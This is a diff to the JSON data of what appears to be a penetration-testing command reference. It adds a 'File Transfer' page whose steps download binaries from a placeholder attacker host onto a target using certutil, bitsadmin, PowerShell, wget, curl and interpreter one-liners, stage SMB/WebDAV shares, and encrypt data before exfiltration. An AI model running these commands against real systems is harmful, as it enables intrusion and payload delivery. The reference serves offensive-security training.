+         "code": "certutil.exe -urlcache -split -f \"http://<ATTACKER_IP>:<LOCAL_PORT>/<BINARY>\" \"C:\\Windows\\Temp\\<BINARY>\"\ncertutil.exe -verifyctl -split -f \"http://<ATTACKER_IP>:<LOCAL_PORT>/<BINARY>\"\nbitsadmin /transfer job /priority foreground \"http://<ATTACKER_IP>:<LOCAL_PORT>/<BINARY>\" \"C:\\Windows\\Temp\\<BINARY>\"\npowershell -NoP -Command \"Invoke-WebRequest 'http://<ATTACKER_IP>:<LOCAL_PORT>/<BINARY>' -OutFile 'C:\\Windows\\Temp\\<BINARY>'\"\npowershell -NoP -Command \"Import-Module BitsTransfer; Start-BitsTransfer -Source 'http://<ATTACKER_IP>:<LOCAL_PORT>/<BINARY>' -Destination 'C:\\Windows\\Temp\\<BINARY>'\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "a reachable HTTP server serving `<BINARY>`. These are LOLBAS techniques; some are monitored by EDR.",
+        "lookFor": "`CertUtil: -urlcache command completed successfully`, a completed BITS job, or a file size that matches the source.",
+        "decision": "the binary lands → verify it (Step 06) and execute. Every method is blocked → try SMB or WebDAV (Step 05).",
+        "next": "Step 06.",
+        "mistake": "downloading to a directory the current user cannot execute from. Use `C:\\Windows\\Temp` or `C:\\Users\\Public`, then check the execution policy for scripts.",
+        "evidence": "the command, the transfer output, the destination path, and the hash."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "transfer",
+       "tags": [
+        "transfer"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "file-transfer-04",
+       "n": "04",
+       "title": "Pull from Linux, or from any host with an interpreter",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "target",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "wget -q \"http://<ATTACKER_IP>:<LOCAL_PORT>/<BINARY>\" -O <BINARY>\ncurl -sS \"http://<ATTACKER_IP>:<LOCAL_PORT>/<BINARY>\" -o <BINARY>\npython3 -c 'import urllib.request; urllib.request.urlretrieve(\"http://<ATTACKER_IP>:<LOCAL_PORT>/<BINARY>\", \"<BINARY>\")'\nphp -r '$f=file_get_contents(\"http://<ATTACKER_IP>:<LOCAL_PORT>/<BINARY>\"); file_put_contents(\"<BINARY>\",$f);'\nperl -e 'use LWP::Simple; getstore(\"http://<ATTACKER_IP>:<LOCAL_PORT>/<BINARY>\", \"<BINARY>\");'"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "a reachable HTTP server. Prefer the native client; use an interpreter only when `wget`/`curl` are missing.",
+        "lookFor": "a file with the same size as the source, then `chmod +x <BINARY>` and run it.",
+        "decision": "the file runs → Step 06. `Permission denied` → check the mount flags (`noexec`) and move to `/tmp` or `/dev/shm`.",
+        "next": "Step 06.",
+        "mistake": "forgetting that `/tmp` can be `noexec` on a hardened host. Test with a tiny binary before uploading the whole toolkit.",
+        "evidence": "the interpreter used, the file size, the mount options if relevant, and the first run."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "transfer",
+       "tags": [
+        "transfer"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "file-transfer-05",
+       "n": "05",
+       "title": "SMB and WebDAV when egress is filtered",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo impacket-smbserver share <PATH> -smb2support -user <USERNAME> -password <PASSWORD>\n# WebDAV over HTTP when 445 is blocked\nsudo wsgidav --host=0.0.0.0 --port=<LOCAL_PORT> --root=<PATH> --auth=anonymous"
+        },
+        {
+         "lang": "bat",
+         "code": "net use \\\\<ATTACKER_IP>\\share /user:<USERNAME> <PASSWORD>\ncopy \\\\<ATTACKER_IP>\\share\\<BINARY> C:\\Windows\\Temp\\<BINARY>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "SMB egress allowed, or HTTP allowed while SMB is blocked. An authenticated share avoids guest-access restrictions on modern Windows.",
+        "lookFor": "the share mounting and the copy completing, or a WebDAV `PROPFIND`/`GET` in the server log.",
+        "decision": "the share mounts → copy the tools and continue. Mount refused → WebDAV, or fall back to HTTPS (Step 02).",
+        "next": "Step 06.",
+        "mistake": "using an unauthenticated share against a host that blocks guest access. Add `-user`/`-password` on the server and the same on `net use`.",
+        "evidence": "the share path, the mount command, the copied file, and the server log."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "transfer",
+       "tags": [
+        "transfer"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "file-transfer-protect-and-finish",
+     "title": "Protect and finish",
+     "rawTitle": "Protect and finish",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "file-transfer-06",
+       "n": "06",
+       "title": "Protect in transit and verify integrity",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sha256sum <BINARY> > <BINARY>.sha256\n# encrypt before exfil when the data is sensitive\nopenssl enc -aes256 -iter 100000 -pbkdf2 -in <OUTPUT_FILE> -out <OUTPUT_FILE>.enc\nopenssl enc -d -aes256 -iter 100000 -pbkdf2 -in <OUTPUT_FILE>.enc -out <OUTPUT_FILE>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "matching SHA-256 values on both sides, and a decrypted file that opens. Encryption is for data in transit, not a substitute for TLS.",
+        "decision": "hashes match → use the file. They differ → re-transfer; a truncated binary or script will fail in confusing ways later.",
+        "next": "Step 07.",
+        "mistake": "comparing file sizes instead of hashes. One changed byte is enough to break an executable and still look plausible.",
+        "evidence": "both hashes, the encryption command, and the successful decryption."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "transfer",
+       "tags": [
+        "transfer"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "file-transfer-07",
+       "n": "07",
+       "title": "Clean up and record the channel",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# on the target\nrm -f <BINARY> <BINARY>.sha256 <OUTPUT_FILE>.enc\n# on Kali: stop the servers started for this transfer\njobs -l\nkill %1 2>/dev/null"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "uploaded tools and staged loot removed, listeners stopped, and a note of which channel worked.",
+        "decision": "the engagement continues → keep only the channel note and re-stage when needed. Finished → remove the share, the WebDAV root and the TLS server.",
+        "next": "reporting.",
+        "mistake": "leaving a world-readable share or an upload server running. It is both a finding and a risk.",
+        "evidence": "the cleanup commands, the channel that worked, and the hash of anything retained."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "transfer",
+       "tags": [
+        "transfer"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "file-transfer-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "80/443 reachable",
+         "HTTP or HTTPS server (Step 02)",
+         "Try SMB first"
+        ],
+        [
+         "Only 445 reachable",
+         "Authenticated SMB share (Step 05)",
+         "Use a guest share"
+        ],
+        [
+         "`certutil` blocked",
+         "BITS, PowerShell or SMB (Steps 03/05)",
+         "Repeat the same command"
+        ],
+        [
+         "No `wget`/`curl`",
+         "Interpreter one-liner (Step 04)",
+         "Assume transfer is impossible"
+        ],
+        [
+         "`/tmp` is `noexec`",
+         "Move to `/dev/shm` or `$HOME`",
+         "chmod harder"
+        ],
+        [
+         "Hash mismatch",
+         "Re-transfer (Step 06)",
+         "Run the file anyway"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "file-transfer-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`404` on download",
+         "Wrong server directory",
+         "`cd` to the file's directory"
+        ],
+        [
+         "Connection refused",
+         "Server bound to localhost",
+         "`--bind 0.0.0.0`"
+        ],
+        [
+         "TLS error",
+         "Self-signed certificate",
+         "Use `-k`, or trust the cert"
+        ],
+        [
+         "SMB mount fails",
+         "Guest access blocked",
+         "Add credentials to server and client"
+        ],
+        [
+         "Executable will not run",
+         "`noexec` mount",
+         "Use `/dev/shm` or `$HOME`"
+        ],
+        [
+         "File size differs",
+         "Truncated transfer",
+         "Re-download and compare hashes"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "file-transfer-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The reachable egress port and the server log line.",
+        "The exact download command and the destination path.",
+        "The SHA-256 of the source and the destination.",
+        "The channel used (HTTP, HTTPS, SMB, WebDAV, interpreter).",
+        "The cleanup commands and confirmation the server stopped."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "file-transfer-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`python3 -m http.server --help`, `certutil /?`, `bitsadmin /?`.",
+        "LOLBAS:",
+        "GTFOBins:",
+        "Impacket:",
+        "WsgiDAV:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "file-transfer-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `python3`, `openssl`, `curl`, `wget`, `base64`, `smbclient` and `impacket` tooling. Windows binaries (`certutil`, `bitsadmin`) are named from the target side and were not executed here. No target was contacted, so every step is **Documented**. Egress rules, mount flags and EDR behaviour are environment dependent; Steps 03–05 are **Advanced** and move files onto the target."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 7,
+   "commandCount": 8
+  },
+  {
    "id": "4011e51238b58122ac9bc9c86520d03e",
    "slug": "active-directory",
    "title": "Active Directory — Complete Command Reference",
@@ -33675,7 +34910,7 @@
         [
          "Documented",
          "Standard technique from the source handbook; not executed and not checked against an installed tool.",
-         "351"
+         "372"
         ]
        ]
       },
@@ -33727,7 +34962,7 @@
          "Kali / Linux",
          "user",
          "AXFR only works if the server allows zone transfer.",
-         "Troubleshooting, Directory & Virtual Host Enumeration, DNS, SMTP, Active Directory"
+         "Troubleshooting, Directory & Virtual Host Enumeration, OSINT & External Footprinting, DNS, SMTP, Active Directory"
         ],
         [
          "**dnsenum**",
@@ -33817,7 +35052,7 @@
          "Kali / Linux",
          "user; root for -sS, -sU, -O and most NSE scripts",
          "Checked on 7.99. --script names must exist in /usr/share/nmap/scripts.",
-         "Troubleshooting, Nmap, FTP, SSH, SMB, DNS, NFS, SMTP, SNMP, Databases, RDP, WinRM, IPMI, TFTP, POP3 & IMAP, Oracle TNS, Rsync, r-services, VNC & X11, HTTP & HTTPS, Common Web Applications, Active Directory, Tunneling & Pivoting"
+         "Troubleshooting, Nmap, Vulnerability Assessment, FTP, SSH, SMB, DNS, NFS, SMTP, SNMP, Databases, RDP, WinRM, IPMI, TFTP, POP3 & IMAP, Oracle TNS, Rsync, r-services, VNC & X11, HTTP & HTTPS, Common Web Applications, Active Directory, Tunneling & Pivoting"
         ],
         [
          "**Node.js**",
@@ -34009,7 +35244,7 @@
          "Kali / Linux",
          "user; root for psexec, smbserver and ntlmrelayx (ports 445/80)",
          "Kali and Debian install impacket-<module> wrappers; a source checkout or upstream pip install gives <module>.py. The arguments are identical.",
-         "NFS, Databases, RDP, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Windows Privilege Escalation"
+         "NFS, Databases, RDP, Shells & File Transfer, File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Windows Privilege Escalation"
         ],
         [
          "**NetExec**",
@@ -34222,7 +35457,7 @@
          "Kali / Linux",
          "user",
          "No default timeout: add --max-time on anything that can hang. -I is HEAD and behaves differently from a GET.",
-         "Troubleshooting, Directory & Virtual Host Enumeration, FTP, WinRM, Debug Ports, POP3 & IMAP, Oracle TNS, HTTP & HTTPS, SQL Injection, Cross-Site Scripting, File Inclusion, Command Injection, File Upload, IDOR, XXE, Common Web Applications, Security Filters & HTTP Verb Tampering, Login Brute Forcing, Web Proxies, Shells & File Transfer, Tunneling & Pivoting"
+         "Troubleshooting, Directory & Virtual Host Enumeration, OSINT & External Footprinting, Vulnerability Assessment, FTP, WinRM, Debug Ports, POP3 & IMAP, Oracle TNS, HTTP & HTTPS, SQL Injection, Cross-Site Scripting, File Inclusion, Command Injection, File Upload, IDOR, XXE, Common Web Applications, Security Filters & HTTP Verb Tampering, Login Brute Forcing, Web Proxies, Shells & File Transfer, File Transfer, Tunneling & Pivoting"
         ],
         [
          "**feroxbuster**",
@@ -34285,7 +35520,7 @@
          "Kali / Linux",
          "user",
          "Checked on 3.6.3. s_client needs </dev/null and -servername for SNI; without the redirect the pipe to x509 hangs.",
-         "SMTP, POP3 & IMAP, HTTP & HTTPS, Web Proxies, Linux Privilege Escalation"
+         "SMTP, POP3 & IMAP, HTTP & HTTPS, Web Proxies, File Transfer, Linux Privilege Escalation"
         ],
         [
          "**sqlmap**",
@@ -34321,7 +35556,7 @@
          "Kali / Linux",
          "user",
          "-m mirrors recursively; anonymous FTP needs anonymous:anonymous@ in the URL.",
-         "FTP, Command Injection, Shells & File Transfer, Linux Privilege Escalation"
+         "FTP, Command Injection, Shells & File Transfer, File Transfer, Linux Privilege Escalation"
         ],
         [
          "**WhatWeb**",
@@ -34642,7 +35877,7 @@
          "Kali / Linux",
          "user; root to bind low ports",
          "OpenBSD netcat has no -e; use mkfifo or the bash /dev/tcp trick. -w sets a timeout.",
-         "Troubleshooting, FTP, SMTP, Debug Ports, POP3 & IMAP, Rsync, r-services, VNC & X11, File Inclusion, Command Injection, Common Web Applications, Exploit Research & Payload Handling, Shells & File Transfer, Tunneling & Pivoting"
+         "Troubleshooting, FTP, SMTP, Debug Ports, POP3 & IMAP, Rsync, r-services, VNC & X11, File Inclusion, Command Injection, Common Web Applications, Exploit Research & Payload Handling, Shells & File Transfer, File Transfer, Tunneling & Pivoting"
         ],
         [
          "**netstat**",
@@ -34687,7 +35922,7 @@
          "Kali / Linux",
          "user",
          "python3 -m http.server is the transfer server; the pty module gives a stable shell.",
-         "SMTP, RDP, Cross-Site Scripting, File Inclusion, Command Injection, XXE, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Linux Privilege Escalation, Tunneling & Pivoting"
+         "SMTP, RDP, Cross-Site Scripting, File Inclusion, Command Injection, XXE, Shells & File Transfer, File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Linux Privilege Escalation, Tunneling & Pivoting"
         ],
         [
          "**rlwrap**",
@@ -34750,7 +35985,7 @@
          "Kali / Linux",
          "user",
          "Flags checked against the build host; -p needs privileges to see every process.",
-         "Troubleshooting, Debug Ports, Web Proxies, Linux Privilege Escalation, Tunneling & Pivoting"
+         "Troubleshooting, Vulnerability Assessment, Debug Ports, Web Proxies, Linux Privilege Escalation, Tunneling & Pivoting"
         ],
         [
          "**ssh-keygen**",
@@ -34951,7 +36186,7 @@
          "Windows",
          "user; admin for account and group changes",
          "net user/group/localgroup are local; net rpc ... on Kali is Samba's client, a different tool with the same name.",
-         "RDP, WinRM, Active Directory, BloodHound, Windows Privilege Escalation"
+         "RDP, WinRM, File Transfer, Active Directory, BloodHound, Windows Privilege Escalation"
         ],
         [
          "**netsh**",
@@ -34978,7 +36213,7 @@
          "Windows",
          "user; admin for machine-level changes",
          "Execution policy and AMSI block many one-liners; -EncodedCommand is the usual workaround and is heavily logged.",
-         "Windows Privilege Escalation"
+         "File Transfer, Windows Privilege Escalation"
         ],
         [
          "**PowerUp**",
@@ -35291,6 +36526,18 @@
    "label": "Metasploit"
   },
   {
+   "id": "osint",
+   "label": "OSINT"
+  },
+  {
+   "id": "vulnscan",
+   "label": "Vulnerability Scan"
+  },
+  {
+   "id": "transfer",
+   "label": "File Transfer"
+  },
+  {
    "id": "impacket",
    "label": "Impacket"
   },
@@ -35321,10 +36568,6 @@
   {
    "id": "shells",
    "label": "Shells"
-  },
-  {
-   "id": "transfer",
-   "label": "File Transfer"
   },
   {
    "id": "pivoting",
@@ -35376,9 +36619,9 @@
    "icon": "🔍",
    "order": 20,
    "description": "Find the target, map the surface and turn a list of open ports into a short list of things worth attacking.",
-   "pageCount": 2,
-   "stepCount": 43,
-   "commandCount": 42
+   "pageCount": 4,
+   "stepCount": 57,
+   "commandCount": 57
   },
   {
    "id": "network",
@@ -35406,9 +36649,9 @@
    "icon": "💥",
    "order": 50,
    "description": "Turn a vulnerability into a shell: research, frameworks, payloads and getting files onto the target.",
-   "pageCount": 3,
-   "stepCount": 36,
-   "commandCount": 40
+   "pageCount": 4,
+   "stepCount": 43,
+   "commandCount": 48
   },
   {
    "id": "ad",
